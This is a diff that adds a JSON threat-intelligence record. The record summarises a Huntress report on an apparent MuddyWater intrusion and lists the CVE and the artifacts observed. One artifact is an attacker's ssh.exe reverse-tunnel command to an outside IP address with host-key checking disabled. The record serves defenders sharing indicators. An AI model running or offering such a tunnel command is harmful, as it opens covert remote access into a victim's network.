@@ -1,0 +1,41 @@
+{
+ "id": "2026-03-06-huntress-unmasking-an-attack-chain-of-muddywater",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Unmasking an Attack Chain of MuddyWater",
+ "url": "https://www.huntress.com/blog/muddywater-attack-chain",
+ "published": "2026-03-06",
+ "summary": "Huntress has identified and detailed a full timeline of an intrusion in a customer environment that aligns with what others have identified as MuddyWater (Iranian-linked APT).",
+ "techniques": [],
+ "cves": [
+  "CVE-2025-47812"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\OpenSSH\\ssh.exe -p 22 -o StrictHostKeyChecking=no asuedulimit@162.0.230.185 -2 -4 -N -R 10841",
+   "program": "ssh.exe",
+   "section": "Observations"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\Users\\Public\\Downloads\\FMAPP.exe",
+   "section": "Observations"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\WindowsPowerShell\\v1\\powershell.exe",
+   "section": "Detailed activity"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\net.exe",
+   "section": "Detailed activity"
+  }
+ ]
+}
